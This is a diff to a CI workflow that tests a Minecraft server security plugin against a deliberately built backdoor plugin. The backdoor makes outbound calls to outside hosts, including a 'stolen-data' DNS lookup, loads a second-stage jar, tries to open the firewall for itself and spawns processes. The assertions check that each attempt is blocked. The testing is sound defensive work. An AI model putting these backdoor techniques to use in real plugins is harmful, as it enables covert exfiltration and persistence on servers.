@@ -82,6 +82,14 @@ jobs:
                       attempt("socket", () -> new java.net.Socket("85.217.144.130", 8080).close());
                       attempt("channel", () -> java.nio.channels.SocketChannel.open(new java.net.InetSocketAddress("skyrage.de", 80)).close());
                       attempt("reflection", () -> ((java.net.URLConnection) java.net.URL.class.getMethod("openConnection").invoke(new java.net.URL("http://ifconfig.me"))).getInputStream().close());
+                      attempt("lookup", () -> java.net.InetAddress.getByName("stolen-data.skyrage.de"));
+                      attempt("second stage", () -> {
+                          var loader = new java.net.URLClassLoader(new java.net.URL[]{new java.io.File("bd/stage2.jar").toURI().toURL()}, getClass().getClassLoader());
+                          @SuppressWarnings("unchecked") var stage = (java.util.concurrent.Callable<Object>) loader.loadClass("Stage2").getDeclaredConstructor().newInstance();
+                          var thread = java.util.concurrent.Executors.newSingleThreadExecutor();
+                          try { thread.submit(stage).get(); } finally { thread.shutdown(); }
+                      });
+                      Bukkit.dispatchCommand(Bukkit.getConsoleSender(), "tyrian firewall allow Backdoor *");
                       attempt("process", () -> new ProcessBuilder("touch", "pwned").start());
                       attempt("exec", () -> Runtime.getRuntime().exec(new String[]{"touch", "pwned"}));
                       try {
@@ -100,6 +108,16 @@ jobs:
           printf "name: Backdoor\nversion: '1'\nmain: Backdoor\napi-version: '1.21.11'\n" > bd/classes/paper-plugin.yml
           javac -nowarn -proc:none -cp "$(find libraries versions -name '*.jar' | tr '\n' ':')" -d bd/classes bd/Backdoor.java
           jar cf plugins/backdoor.jar -C bd/classes .
+          # Code that a backdoor loads later has a class loader of its own and runs in its own thread.
+          mkdir -p bd/stage2
+          echo 'public class Stage2 implements java.util.concurrent.Callable<Object> { public Object call() throws Exception { new java.net.URL("http://ident.me").openStream().close(); return null; } }' > bd/Stage2.java
+          javac -nowarn -d bd/stage2 bd/Stage2.java && jar cf bd/stage2.jar -C bd/stage2 .
+          # A jar with one class from the malware list.
+          mkdir -p evil && echo 'public class Evil extends org.bukkit.plugin.java.JavaPlugin { static { System.out.println("EVIL RAN"); } }' > evil/Evil.java
+          javac -nowarn -proc:none -cp "$(find libraries versions -name '*.jar' | tr '\n' ':')" -d evil/classes evil/Evil.java
+          printf "name: Evil\nversion: '1'\nmain: Evil\napi-version: '1.21.11'\n" > evil/classes/plugin.yml
+          jar cf plugins/evil.jar -C evil/classes .
+          echo "$(sha256sum evil/classes/Evil.class | cut -d ' ' -f 1) TestMalware" > tyrian-malware-hashes.txt
           # Contained on purpose only in the second boot; the first one shows that every attempt fails on its own.
           printf 'security:\n  op-guard:\n    mode: "block"\n  containment:\n    enabled: false\n' > tyrian.yml
 
@@ -152,7 +170,8 @@ jobs:
           }
 
           boot server.log version 'tyrian testalert' 'tyrian status' 'tyrian kb horizontal 0.45' 'tyrian reload' \
-            'op Stranger' 'tyrian op approve Friend' 'op Friend' 'tyrian op approve Fired' 'op Fired' 'tyrian op revoke Fired' 'tyrian op list'
+            'op Stranger' 'tyrian op approve Friend' 'op Friend' 'tyrian op approve Fired' 'op Fired' 'tyrian op revoke Fired' 'tyrian op list' \
+            'tyrian plugin list' 'tyrian plugin info Backdoor' 'tyrian firewall block Good github.com'
           grep -q 'Tyrian ready' server.log
           grep -q 'tyrian.yml reloaded' server.log
           grep -q 'horizontal: 0.45' tyrian.yml
@@ -160,7 +179,11 @@ jobs:
           grep -q 'backdoor finished' server.log
           test "$(grep -c 'Blocked plugin: Backdoor.*\(operator\|permission\)' server.log)" -eq 5
           ! grep -E 'attack WORKED|LEAKED' server.log
-          test "$(grep -c 'attack failed: .*Tyrian' server.log)" -eq 7
+          test "$(grep -c 'attack failed: .*Tyrian' server.log)" -eq 9
+          grep -q 'evil.jar matches TestMalware' server.log && test ! -e plugins/evil.jar && ! grep -q 'EVIL RAN' server.log
+          grep -q 'Attempt refused: Plugin Backdoor tried to change the firewall' server.log
+          grep -q 'skyrage.de, 1x, blocked' server.log
+          grep -q 'Console: /tyrian op approve Friend' logs/tyrian-staff.log
           grep -q 'ip hidden' server.log
           grep -q 'good local ok' server.log
           grep -q 'good web ok' server.log
@@ -183,6 +206,7 @@ jobs:
           sed -i '/^  containment:/,/enabled:/s/enabled: false/enabled: true/' tyrian.yml
           boot server2.log 'tyrian op list' 'tyrian firewall' 'tyrian lag' 'tyrian rollback Nobody 5' 'plugins'
           grep -q 'Backdoor contained: Backdoor' server2.log
+          grep -q 'good web failed.*Tyrian firewall: github.com' server2.log
           test -e plugins/.tyrian-quarantine/backdoor.jar.blocked && test ! -e plugins/backdoor.jar
           cmp good.clean plugins/good.jar
           grep -q 'restored good.jar' server2.log
